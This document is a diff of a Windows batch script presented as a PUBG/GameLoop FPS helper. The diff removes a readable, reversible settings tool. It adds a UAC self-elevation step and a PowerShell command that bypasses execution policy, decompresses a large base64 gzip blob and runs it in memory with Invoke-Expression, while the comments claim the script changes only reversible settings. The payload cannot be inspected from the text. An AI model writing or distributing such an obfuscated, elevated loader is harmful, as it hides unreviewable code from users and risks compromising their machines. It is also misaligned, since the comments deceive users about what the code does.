@@ -1,195 +1,23 @@
 @echo off
-setlocal EnableExtensions EnableDelayedExpansion
+setlocal
 chcp 65001 >nul
 title Reza Game Tools - PUBG GameLoop FPS Helper
 
-set "BACKUP_DIR=%~dp0PUBG_FPS_Backup"
-set "GPU_KEY=HKCU\Software\Microsoft\DirectX\UserGpuPreferences"
-set "POWER_FILE=%BACKUP_DIR%\PreviousPowerPlan.txt"
-set "GPU_BACKUP=%BACKUP_DIR%\PreviousGpuPreferences.reg"
-set "GPU_WAS_MISSING=%BACKUP_DIR%\GpuPreferencesDidNotExist.txt"
-set "TARGETS=%BACKUP_DIR%\GameLoopGpuTargets.txt"
-set "GPU_SAFE=1"
+rem This single BAT contains its PowerShell helper internally.
+rem It changes only reversible Windows settings; it does not edit PUBG data or keymapping.
 
-if not exist "%BACKUP_DIR%" md "%BACKUP_DIR%" >nul 2>&1
-
-:MENU
-cls
-echo ============================================================
-echo       REZA GAME TOOLS - PUBG / GAMELOOP FPS HELPER
-echo ============================================================
-echo.
-echo PC profile: Core i5-4570 / 16 GB RAM / Radeon RX 580 8 GB
-echo This tool changes safe Windows settings only.
-echo It does NOT edit PUBG files, keymapping, or Android settings.
-echo.
-echo 1. Apply safe FPS profile
-echo 2. Re-apply GameLoop process priority (run after opening PUBG)
-echo 3. Restore previous Windows power plan and GPU preferences
-echo 4. Create system / GameLoop diagnostic report
-echo 5. Exit
-echo.
-choice /c 12345 /n /m "Select 1-5: "
-if errorlevel 5 goto END
-if errorlevel 4 goto DIAG
-if errorlevel 3 goto RESTORE
-if errorlevel 2 goto PRIORITY
-if errorlevel 1 goto APPLY
-
-:APPLY
-cls
-echo [1/4] Saving the original Windows power plan (only on first run)...
-if not exist "%POWER_FILE%" (
-  for /f "tokens=4" %%G in ('powercfg /getactivescheme 2^>nul') do set "OLD_PLAN=%%G"
-  if defined OLD_PLAN echo !OLD_PLAN!>"%POWER_FILE%"
-) else (
-  echo Existing backup found; keeping the original power plan backup.
-)
-
-echo [2/4] Backing up original Windows GPU preferences (only on first run)...
-if not exist "%GPU_BACKUP%" if not exist "%GPU_WAS_MISSING%" (
-  reg query "%GPU_KEY%" >nul 2>&1
-  if not errorlevel 1 (
-    reg export "%GPU_KEY%" "%GPU_BACKUP%" /y >nul 2>&1
-    if errorlevel 1 (
-      echo WARNING: GPU preference backup failed. GPU preferences will not be changed.
-      set "GPU_SAFE=0"
-    )
-  ) else (
-    echo This key did not exist before this tool.>"%GPU_WAS_MISSING%"
-  )
-) else (
-  echo Existing GPU preference backup found; keeping the original backup.
-)
-if exist "%TARGETS%" del "%TARGETS%" >nul 2>&1
-
-echo [3/4] Switching Windows to the High performance power plan...
-powercfg /setactive SCHEME_MIN
+fltmc >nul 2>&1
 if errorlevel 1 (
-  echo WARNING: Windows could not activate the High performance power plan.
-) else (
-  echo High performance power plan activated.
+  echo Administrator permission is required for the Windows power plan.
+  echo Click Yes on the Windows UAC prompt.
+  powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "Start-Process -FilePath '%~f0' -Verb RunAs"
+  exit /b
 )
 
-echo [4/4] Finding GameLoop renderers and selecting the high-performance GPU...
-for %%D in ("%ProgramFiles%\TxGameAssistant" "%ProgramFiles(x86)%\TxGameAssistant") do (
-  if exist "%%~D" (
-    for /r "%%~D" %%F in (AndroidEmulatorEn.exe AndroidEmulatorEx.exe aow_exe.exe) do (
-      if exist "%%~fF" call :SET_GPU "%%~fF"
-    )
-  )
-)
-if not exist "%TARGETS%" (
-  echo No known GameLoop renderer executable was found under standard folders.
-  echo GPU preference was not changed. The actual path may be custom.
-) else (
-  echo Windows high-performance GPU preference was set for detected GameLoop renderer files.
-)
-
-echo.
-echo Applying temporary AboveNormal priority to running GameLoop renderer processes...
-call :SET_PRIORITY
-
-echo.
-echo Done. Close and reopen GameLoop, then test PUBG in Training Ground.
-echo If the emulator was not open, choose option 2 after launching PUBG.
-echo This tool does not guarantee a specific FPS value.
-echo.
-pause
-goto MENU
-
-:SET_GPU
-if "%GPU_SAFE%"=="0" exit /b 0
-findstr /i /x /c:"%~1" "%TARGETS%" >nul 2>&1
+powershell.exe -NoLogo -NoProfile -ExecutionPolicy Bypass -Command "$b=[Convert]::FromBase64String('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');$m=New-Object IO.MemoryStream(,$b);$z=New-Object IO.Compression.GzipStream($m,[IO.Compression.CompressionMode]::Decompress);$r=New-Object IO.StreamReader($z,[Text.Encoding]::UTF8);$s=$r.ReadToEnd();$r.Close();$z.Close();$m.Close();Invoke-Expression $s"
 if errorlevel 1 (
-  >>"%TARGETS%" echo %~1
-  reg add "%GPU_KEY%" /v "%~1" /t REG_SZ /d "GpuPreference=2;" /f >nul 2>&1
-  if errorlevel 1 echo WARNING: Could not set GPU preference for %~1
+  echo.
+  echo The helper could not complete. Check PowerShell / Windows permissions.
+  pause
 )
-exit /b 0
-
-:PRIORITY
-cls
-echo Setting AboveNormal priority for running GameLoop renderer processes...
-call :SET_PRIORITY
-echo.
-echo If PUBG was not open, launch it first and run option 2 again.
-echo The priority returns to its normal default after the emulator process closes.
-echo.
-pause
-goto MENU
-
-:SET_PRIORITY
-powershell -NoProfile -ExecutionPolicy Bypass -Command "$names=@('AndroidEmulatorEn','AndroidEmulatorEx','aow_exe'); $found=$false; foreach($n in $names){ Get-Process -Name $n -ErrorAction SilentlyContinue | ForEach-Object { try { $_.PriorityClass=[System.Diagnostics.ProcessPriorityClass]::AboveNormal; Write-Host ('Priority set: '+$_.ProcessName); $found=$true } catch { Write-Host ('Could not change priority: '+$_.ProcessName) } } }; if(-not $found){ Write-Host 'No known GameLoop renderer process is running. Open PUBG in GameLoop and retry.' }"
-exit /b 0
-
-:RESTORE
-cls
-echo Restoring the previous Windows power plan...
-if exist "%POWER_FILE%" (
-  set /p OLD_PLAN=<"%POWER_FILE%"
-  if defined OLD_PLAN (
-    powercfg /setactive !OLD_PLAN!
-    if errorlevel 1 echo WARNING: The saved power plan is no longer available.
-    if not errorlevel 1 echo Previous power plan restored.
-  )
-) else (
-  echo No saved power-plan backup was found.
-)
-
-echo Restoring previous Windows GPU preferences...
-if exist "%GPU_BACKUP%" (
-  reg import "%GPU_BACKUP%" >nul 2>&1
-  if errorlevel 1 (echo WARNING: Could not import the saved GPU preferences.) else echo Previous GPU preferences restored.
-) else if exist "%GPU_WAS_MISSING%" (
-  if exist "%TARGETS%" (
-    for /f "usebackq delims=" %%P in ("%TARGETS%") do reg delete "%GPU_KEY%" /v "%%P" /f >nul 2>&1
-  )
-  echo This tool's GPU preference entries were removed; other GPU preferences were left alone.
-) else (
-  echo No saved GPU-preference backup was found; no registry change was made.
-)
-echo.
-echo If GameLoop is still open, close it and start it again to clear temporary process priority.
-echo.
-pause
-goto MENU
-
-:DIAG
-cls
-echo Creating diagnostic report...
-set "REPORT=%~dp0PUBG_GameLoop_FPS_Report.txt"
-(
-  echo Reza Game Tools - PUBG / GameLoop FPS Diagnostic
-  echo Date: %DATE% %TIME%
-  echo.
-  echo --- CPU ---
-  powershell -NoProfile -Command "Get-CimInstance Win32_Processor | Select-Object -ExpandProperty Name"
-  echo.
-  echo --- RAM ---
-  powershell -NoProfile -Command "'{0:N1} GB total RAM' -f ((Get-CimInstance Win32_ComputerSystem).TotalPhysicalMemory/1GB)"
-  echo.
-  echo --- GPU ---
-  powershell -NoProfile -Command "Get-CimInstance Win32_VideoController | ForEach-Object { $_.Name }"
-  echo.
-  echo --- Active power plan ---
-  powercfg /getactivescheme
-  echo.
-  echo --- GameLoop processes ---
-  powershell -NoProfile -Command "Get-Process -ErrorAction SilentlyContinue | Where-Object { $_.ProcessName -match 'AndroidEmulator|aow_exe|AppMarket|QMEmulator' } | Select-Object ProcessName,Id,PriorityClass"
-  echo.
-  echo --- Detected GameLoop renderer files ---
-  if exist "%TARGETS%" type "%TARGETS%"
-) >"%REPORT%" 2>&1
-echo.
-echo Report saved:
-echo %REPORT%
-echo Send this report if the GameLoop install path or renderer files were not detected.
-echo.
-start notepad.exe "%REPORT%"
-pause
-goto MENU
-
-:END
 endlocal
-exit /b 0
